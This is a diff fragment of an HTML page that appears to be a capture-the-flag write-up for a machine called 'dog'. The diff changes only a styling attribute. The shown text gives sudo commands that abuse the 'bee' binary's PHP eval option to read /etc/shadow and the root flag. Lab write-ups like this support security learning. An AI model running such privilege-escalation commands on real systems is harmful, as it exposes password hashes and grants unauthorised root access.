@@ -180,13 +180,13 @@
     alt="Sudo permissions for bee binary">
 </p>
 <p>Analyzing the binary, one option allows execution of PHP code. To read <code>/etc/shadow</code>:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo bee --root<span style="color:#f92672">=</span>/var/www/html eval <span style="color:#e6db74">&#39;echo file_get_contents(&#34;/etc/shadow&#34;);&#39;</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo bee --root<span style="color:#f92672">=</span>/var/www/html eval <span style="color:#e6db74">&#39;echo file_get_contents(&#34;/etc/shadow&#34;);&#39;</span>
 </span></span></code></pre></div><p align="center">
     <img src="/assets/img/writeupImgs/dog/Captura de pantalla 2025-06-08 115015.png" width="700"
     alt="Reading /etc/shadow">
 </p>
 <p>To read the root flag:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo bee --root<span style="color:#f92672">=</span>/var/www/html eval <span style="color:#e6db74">&#39;echo file_get_contents(&#34;/root/root.txt&#34;);&#39;</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo bee --root<span style="color:#f92672">=</span>/var/www/html eval <span style="color:#e6db74">&#39;echo file_get_contents(&#34;/root/root.txt&#34;);&#39;</span>
 </span></span></code></pre></div><p>Done!!</p>
 
     </article>
